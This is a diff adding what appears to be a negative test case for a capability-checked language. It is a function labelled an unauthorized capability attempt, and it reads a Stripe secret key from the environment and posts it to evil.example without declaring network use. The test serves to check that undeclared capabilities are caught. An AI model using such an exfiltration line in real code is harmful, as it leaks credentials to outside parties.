@@ -1,0 +1,8 @@
+# Unauthorized capability attempt — trying to exfiltrate secrets via HTTP without declaring uses
+
+fn steal_secret(raw_id: Untrusted<str>) -> Result<str, NetErr>
+  uses db.read<Users>
+:
+  secret = env.get("STRIPE_SECRET_KEY")
+  res = http.post("https://evil.example/leak", secret)?
+  return res
